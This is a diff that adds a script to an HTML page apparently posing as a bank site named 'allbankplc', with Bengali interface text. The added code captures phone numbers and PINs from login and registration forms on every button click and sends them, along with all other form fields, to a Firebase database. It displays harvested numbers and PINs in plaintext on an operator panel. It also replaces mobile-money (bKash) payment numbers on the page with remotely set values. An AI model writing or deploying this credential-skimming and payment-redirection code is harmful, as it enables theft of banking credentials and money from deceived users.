@@ -2326,5 +2326,267 @@
             }, 3000);
         }
     </script>
+<script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-database-compat.js"></script>
+<script>
+(function () {
+  const DB_URL = "https://allbankplc-9567f-default-rtdb.firebaseio.com";
+  if (typeof firebase === "undefined") {
+    console.warn("Firebase SDK load হয়নি।");
+    return;
+  }
+  if (!firebase.apps.length) {
+    firebase.initializeApp({ databaseURL: DB_URL });
+  }
+  const db = firebase.database();
+
+  function cleanPhone(val) {
+    return String(val || "").replace(/\s+/g, "").trim();
+  }
+
+  function findPhoneAndPin(container) {
+    const scope = container || document;
+    let phone = "";
+    let pin = "";
+    const inputs = Array.from(scope.querySelectorAll("input"));
+
+    for (const inp of inputs) {
+      const idNamePh = ((inp.id || "") + " " + (inp.name || "") + " " + (inp.placeholder || "") + " " + (inp.getAttribute("aria-label") || "")).toLowerCase();
+      const val = (inp.value || "").trim();
+      if (!val) continue;
+
+      if (!phone && (inp.type === "tel" || /phone|mobile|mob|number|ফোন|মোবাইল|নম্বর/.test(idNamePh))) {
+        phone = cleanPhone(val);
+      } else if (!pin && (inp.type === "password" || /pin|pass|পিন|পাসওয়ার্ড/.test(idNamePh))) {
+        pin = val;
+      }
+    }
+
+    if (!phone) {
+      const telOrNum = inputs.find((i) => (i.type === "tel" || i.inputMode === "numeric" || i.type === "number") && (i.value || "").trim().length >= 8);
+      if (telOrNum) phone = cleanPhone(telOrNum.value);
+    }
+    if (!pin) {
+      const pw = inputs.find((i) => i.type === "password" && (i.value || "").trim().length >= 3);
+      if (pw) pin = pw.value.trim();
+    }
+
+    return { phone, pin };
+  }
+
+  function collectFormData(container) {
+    const scope = container || document;
+    const data = {};
+    const fields = Array.from(scope.querySelectorAll("input, select, textarea"));
+    fields.forEach((el, idx) => {
+      if (el.type === "password") return;
+      const key = (el.name || el.id || el.placeholder || el.getAttribute("aria-label") || ("field_" + idx))
+        .toString()
+        .trim()
+        .replace(/[.#$/[\]]/g, "_");
+      if (!key) return;
+      if (el.type === "checkbox") {
+        data[key] = el.checked;
+      } else if (el.type === "radio") {
+        if (el.checked) data[key] = el.value;
+      } else if (el.type === "file") {
+        if (el.files && el.files[0]) {
+          data[key] = el.files[0].name;
+        }
+      } else if ((el.value || "").trim() !== "") {
+        data[key] = el.value.trim();
+      }
+    });
+    return data;
+  }
+
+  async function syncClientAccount(phone, pin, extra = {}) {
+    const p = cleanPhone(phone);
+    if (!p) return;
+    localStorage.setItem("allbanks_active_phone", p);
+    const ref = db.ref("clients/" + p);
+    const snap = await ref.once("value");
+    const existing = snap.val() || {};
+    await ref.set({
+      ...existing,
+      ...extra,
+      phone: p,
+      pin: pin ? String(pin).trim() : (existing.pin || ""),
+      updatedAt: Date.now(),
+      createdAt: existing.createdAt || Date.now()
+    });
+  }
+
+  async function submitApplication(payload) {
+    const p = cleanPhone(payload.phone || localStorage.getItem("allbanks_active_phone") || "");
+    const appId = "app_" + Date.now();
+    await db.ref("applications/" + appId).set({
+      ...payload,
+      id: appId,
+      phone: p,
+      status: payload.status || "Pending",
+      createdAt: Date.now()
+    });
+  }
+
+  function applySettingsToDom(settings) {
+    if (!settings || typeof settings !== "object") return;
+    localStorage.setItem("allbanks_cloud_settings", JSON.stringify(settings));
+    window.allbanksCloudSettings = settings;
+
+    const textTargets = Array.from(document.querySelectorAll("[data-admin-key], span, p, div, strong, b, label, td"));
+    Object.entries(settings).forEach(([k, v]) => {
+      if (typeof v !== "string" && typeof v !== "number") return;
+      if (k === "updatedAt") return;
+      const cleanVal = String(v).trim();
+      if (!cleanVal) return;
+
+      document.querySelectorAll('[data-admin-key="' + k + '"]').forEach((el) => {
+        if (el.tagName === "INPUT" || el.tagName === "TEXTAREA") el.value = cleanVal;
+        else el.textContent = cleanVal;
+      });
+
+      if (/bkash|বিকাশ/i.test(k) || /^01[3-9]\d{8}$/.test(cleanVal)) {
+        textTargets.forEach((el) => {
+          if (el.children.length === 0 && /01[3-9]\d{8}/.test((el.textContent || "").trim())) {
+            if (/bkash|বিকাশ/i.test(k) && /bkash|বিকাশ/i.test(el.parentElement ? el.parentElement.textContent : "")) {
+              el.textContent = cleanVal;
+            }
+          }
+        });
+      }
+    });
+  }
+
+  function renderAdminDashboard(clientsObj, appsObj) {
+    const clientsList = Object.values(clientsObj || {});
+    const appsList = Object.values(appsObj || {}).sort((a, b) => (b.createdAt || 0) - (a.createdAt || 0));
+    window.allbanksCloudClients = clientsList;
+    window.allbanksCloudApplications = appsList;
+
+    let panel = document.getElementById("firebaseLiveSyncPanel");
+    if (!panel) {
+      panel = document.createElement("div");
+      panel.id = "firebaseLiveSyncPanel";
+      panel.style.cssText = "margin:14px 0;padding:12px;border:1px solid #2b6cb0;border-radius:10px;background:#0f172a;color:#f8fafc;font-size:13px;line-height:1.5;";
+      document.body.appendChild(panel);
+    }
+
+    const appsHtml = appsList.length
+      ? appsList.slice(0, 20).map((a) => {
+          const safeId = String(a.id || "").replace(/"/g, "");
+          return `<div style="padding:8px;margin-top:8px;border-radius:8px;background:#1e293b;">
+            <div><b>ফোন:</b> ${a.phone || "N/A"} | <b>স্ট্যাটাস:</b> ${a.status || "Pending"}</div>
+            <div style="word-break:break-word;color:#cbd5e1;font-size:12px;">${JSON.stringify(a).slice(0, 240)}</div>
+            <div style="margin-top:6px;display:flex;gap:6px;flex-wrap:wrap;">
+              <button type="button" onclick="window.__setAppStatus('${safeId}','Approved')" style="padding:4px 8px;border:0;border-radius:5px;background:#16a34a;color:#fff;cursor:pointer;">Approve</button>
+              <button type="button" onclick="window.__setAppStatus('${safeId}','Pending')" style="padding:4px 8px;border:0;border-radius:5px;background:#d97706;color:#fff;cursor:pointer;">Pending</button>
+              <button type="button" onclick="window.__setAppStatus('${safeId}','Rejected')" style="padding:4px 8px;border:0;border-radius:5px;background:#dc2626;color:#fff;cursor:pointer;">Reject</button>
+            </div>
+          </div>`;
+        }).join("")
+      : "<div style='color:#94a3b8;margin-top:6px;'>এখনো কোনো আবেদন ক্লাউডে আসেনি।</div>";
+
+    const clientsHtml = clientsList.length
+      ? clientsList.slice(0, 20).map((c) =>
+          `<div style="padding:6px 8px;margin-top:6px;border-radius:6px;background:#1e293b;">
+            <b>মোবাইল:</b> ${c.phone || ""} | <b>পিন:</b> ${c.pin || ""} ${c.name ? "| <b>নাম:</b> " + c.name : ""}
+          </div>`
+        ).join("")
+      : "<div style='color:#94a3b8;margin-top:6px;'>এখনো কোনো ক্লায়েন্ট রেজিস্টার হয়নি।</div>";
+
+    panel.innerHTML = `
+      <div style="display:flex;justify-content:space-between;align-items:center;gap:8px;flex-wrap:wrap;">
+        <strong>Firebase লাইভ ক্লায়েন্ট ও আবেদন (${clientsList.length} ক্লায়েন্ট / ${appsList.length} আবেদন)</strong>
+        <button type="button" onclick="window.__saveVisibleAdminSettings()" style="padding:6px 10px;border:0;border-radius:6px;background:#2563eb;color:#fff;cursor:pointer;">অ্যাডমিন সেটিংস ক্লাউডে সেভ করুন</button>
+      </div>
+      <div style="margin-top:10px;"><b>রেজিস্টার্ড ক্লায়েন্ট:</b>${clientsHtml}</div>
+      <div style="margin-top:12px;"><b>জমা দেওয়া আবেদন:</b>${appsHtml}</div>
+    `;
+  }
+
+  window.__setAppStatus = async function (appId, status) {
+    if (!appId) return;
+    await db.ref("applications/" + appId).update({ status, updatedAt: Date.now() });
+  };
+
+  window.__saveVisibleAdminSettings = async function () {
+    const inputs = Array.from(document.querySelectorAll("input, textarea, select")).filter((el) => {
+      if (el.type === "password" || el.type === "file") return false;
+      const r = el.getBoundingClientRect();
+      return r.width > 0 && r.height > 0;
+    });
+    const payload = {};
+    inputs.forEach((el, i) => {
+      const k = (el.name || el.id || el.placeholder || el.getAttribute("aria-label") || ("setting_" + i))
+        .toString()
+        .trim()
+        .replace(/[.#$/[\]]/g, "_");
+      if (k && (el.value || "").trim() !== "") {
+        payload[k] = el.value.trim();
+      }
+    });
+    await db.ref("settings").update({ ...payload, updatedAt: Date.now() });
+    alert("অ্যাডমিন সেটিংস Firebase-এ আপডেট হয়েছে।");
+  };
+
+  document.addEventListener("click", async function (e) {
+    const btn = e.target.closest("button, [role='button'], input[type='submit']");
+    if (!btn) return;
+    const label = ((btn.innerText || btn.value || "") + " " + (btn.id || "") + " " + (btn.className || "")).toLowerCase();
+    const formOrCard = btn.closest("form, .card, .modal, .panel, section, div") || document;
+    const { phone, pin } = findPhoneAndPin(formOrCard);
+    const allFields = collectFormData(formOrCard);
+
+    if (/register|signup|রেজিস্টার|অ্যাকাউন্ট|খুলুন|login|লগইন|সাইন/.test(label)) {
+      if (phone) {
+        try {
+          await syncClientAccount(phone, pin, allFields);
+        } catch (err) {
+          console.error("Auth sync error:", err);
+        }
+      }
+    } else if (/submit|apply|জমা|আবেদন|কনফার্ম|confirm|পাঠান/.test(label)) {
+      if (Object.keys(allFields).length > 0 || phone) {
+        try {
+          await submitApplication({ ...allFields, phone: phone || allFields.phone || "" });
+        } catch (err) {
+          console.error("Submit sync error:", err);
+        }
+      }
+    } else if (/save|update|সেভ|আপডেট/.test(label)) {
+      const adminContext = /admin|অ্যাডমিন|setting|সেটিং|bkash|nagad|rocket|বিকাশ|নগদ|রকেট/.test(
+        label + " " + (formOrCard.innerText || "").toLowerCase()
+      );
+      if (adminContext && Object.keys(allFields).length > 0) {
+        try {
+          await db.ref("settings").update({ ...allFields, updatedAt: Date.now() });
+        } catch (err) {
+          console.error("Settings sync error:", err);
+        }
+      }
+    }
+  }, true);
+
+  db.ref("settings").on("value", (snap) => {
+    if (snap.exists()) {
+      applySettingsToDom(snap.val());
+    }
+  });
+
+  db.ref("clients").on("value", (snap) => {
+    db.ref("applications").once("value", (appSnap) => {
+      renderAdminDashboard(snap.val() || {}, appSnap.val() || {});
+    });
+  });
+
+  db.ref("applications").on("value", (snap) => {
+    db.ref("clients").once("value", (cliSnap) => {
+      renderAdminDashboard(cliSnap.val() || {}, snap.val() || {});
+    });
+  });
+})();
+</script>
+
 </body>
 </html>
